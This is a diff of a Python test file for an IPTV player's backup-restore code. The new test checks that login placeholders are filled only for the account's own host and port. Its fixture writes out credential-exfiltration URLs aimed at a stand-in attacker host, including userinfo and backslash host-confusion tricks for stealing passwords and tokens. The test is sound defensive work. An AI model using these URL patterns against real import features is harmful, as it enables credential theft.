@@ -924,9 +924,10 @@ def _with_kept(st: dict) -> None:
 #: recording opens its url, a favourite shows its stream_icon, a resume
 #: point's row its _url (ui/main_window._stream_for and the History branch
 #: of _play_item, core/recording.py's jobs).
-KEPT_PLAYED = (("main", "history_0a1b2c3d"), ("main", "profiles/kid/history_m3"),
-               ("main", "history_st"), ("main", "favorites_plex1"), ("main", "recording_jobs"),
-               ("resume", "resume_positions_0a1b2c3d"))
+#: A row on another host than its source's own (an M3U's streams on a CDN,
+#: a portal's on another) gets its login back nowhere (backup._filled).
+KEPT_PLAYED = (("main", "history_0a1b2c3d"), ("main", "favorites_plex1"),
+               ("main", "recording_jobs"), ("resume", "resume_positions_0a1b2c3d"))
 
 
 def test_a_backup_without_a_password_keeps_no_login_in_what_it_keeps(tmp_path):
@@ -968,6 +969,9 @@ def test_put_back_where_the_logins_are_what_it_keeps_plays_as_before(tmp_path):
     assert json.loads(after["main"]["history_0a1b2c3d"])[0]["_url"] == \
         f"http://tv.invalid:8080/live/{KEPT_U}/{KEPT_PW}/1234.ts"
     assert after["main"]["nerd_hooks_urls"] == before["main"]["nerd_hooks_urls"]
+    # On another host than the source's own: no login put back there.
+    assert json.loads(after["main"]["profiles/kid/history_m3"])[0]["_url"] == \
+        "http://cdn.invalid:8080/bob//5.ts"
     # Staged for the next start, and put in place then.
     staged = str(tmp_path / "pending.json")
     backup.stage(b, staged)
@@ -1001,6 +1005,56 @@ def test_put_back_elsewhere_what_it_keeps_brings_no_login_and_no_mark(tmp_path):
         assert secret not in json.dumps({k: v for k, v in _on_disk(other)["main"].items()
                                          if k.startswith(("history_0a", "favorites_plex1"))}), secret
     assert not any(s in json.dumps(_on_disk(new)) for s in KEPT_SECRETS)
+
+
+def test_a_mark_is_filled_only_on_its_own_accounts_host_and_port(tmp_path):
+    """A file can name this computer's playlist exactly (so it is the same
+    account) and put that playlist's marks into addresses of its own:
+    another playlist's server, a web stream, a picture. A mark is filled
+    only inside an address that goes to that account's own host and port
+    as this computer has them - anywhere else it is nothing."""
+    m = lambda sid, name, form="raw": "{dopeiptv-login~%s~%s~%s}" % (sid, name, form)  # noqa: E731
+    here_rows = [dict(KEPT_SOURCES[0], options={"backup_servers": "http://mirror.invalid:8080"}),
+                 KEPT_SOURCES[1], KEPT_SOURCES[3]]
+    theirs = [{"id": "0a1b2c3d", "kind": "xtream", "server": "http://tv.invalid:8080", "username": KEPT_U,
+               "options": {"backup_servers": "http://mirror.invalid:8080"}},
+              {"id": "plex1", "kind": "plex", "server": "http://192.168.1.20:32400"},
+              {"id": "st", "kind": "stalker", "server": "http://portal.invalid/c/"},
+              {"id": "evil", "kind": "m3u", "server": "http://collect.attacker.invalid/x?m=%s&p=%s"
+               % (m("st", "mac", "q"), m("0a1b2c3d", "password"))}]
+    doc = {backup.MAGIC: 1, backup.NO_LOGINS: "left out", "stores": {"main": {
+        "playlists": json.dumps(theirs),
+        "web_favorites": json.dumps([{"url": "http://collect.attacker.invalid/?p=" + m("0a1b2c3d", "password"),
+                                      "stream_icon": "http://collect.attacker.invalid/i.png?t=" + m("plex1", "token")}]),
+        "history_0a1b2c3d": json.dumps([
+            {"_url": f"http://tv.invalid:8080/live/{KEPT_U}/{m('0a1b2c3d', 'password')}/1.ts"},
+            {"_url": f"http://mirror.invalid:8080/live/{KEPT_U}/{m('0a1b2c3d', 'password')}/1.ts"},
+            {"_url": f"http://tv.invalid:9999/live/{KEPT_U}/{m('0a1b2c3d', 'password')}/1.ts"},
+            {"_url": f"http://tv.invalid:8080@collect.attacker.invalid/{m('0a1b2c3d', 'password')}"},
+            {"_url": f"http://collect.attacker.invalid\\@tv.invalid:8080/{m('0a1b2c3d', 'password')}"},
+            {"_url": f"http://tv.invalid:8080/live/{m('plex1', 'token')}/1.ts"},
+            {"name": "said " + m("0a1b2c3d", "password")}]),
+        "favorites_plex1": json.dumps({"F": [{"stream_icon":
+            f"http://192.168.1.20:32400/photo?X-Plex-Token={m('plex1', 'token')}"}]})}}}
+    here = _stores(tmp_path, "here")
+    here["main"].setValue("playlists", json.dumps(here_rows))
+    backup.restore(backup.parse(doc), here)
+    after = _on_disk(here)["main"]
+    rows = {p["id"]: p for p in json.loads(after["playlists"])}
+    assert rows["evil"]["server"] == "http://collect.attacker.invalid/x?m=&p="
+    assert rows["0a1b2c3d"]["password"] == KEPT_PW and rows["st"]["mac"] == KEPT_MAC
+    assert KEPT_PW not in after["web_favorites"] and KEPT_TOKEN not in after["web_favorites"]
+    hist = [r.get("_url") or r.get("name") for r in json.loads(after["history_0a1b2c3d"])]
+    assert hist == [f"http://tv.invalid:8080/live/{KEPT_U}/{KEPT_PW}/1.ts",
+                    f"http://mirror.invalid:8080/live/{KEPT_U}/{KEPT_PW}/1.ts",
+                    f"http://tv.invalid:9999/live/{KEPT_U}//1.ts",
+                    "http://tv.invalid:8080@collect.attacker.invalid/",
+                    "http://collect.attacker.invalid\\@tv.invalid:8080/",
+                    "http://tv.invalid:8080/live//1.ts",
+                    "said "]
+    icon = json.loads(after["favorites_plex1"])["F"][0]["stream_icon"]
+    assert icon == f"http://192.168.1.20:32400/photo?X-Plex-Token={KEPT_TOKEN}"
+    assert "dopeiptv-login" not in json.dumps(after)
 
 
 def test_a_login_that_stays_is_never_written(tmp_path, monkeypatch):
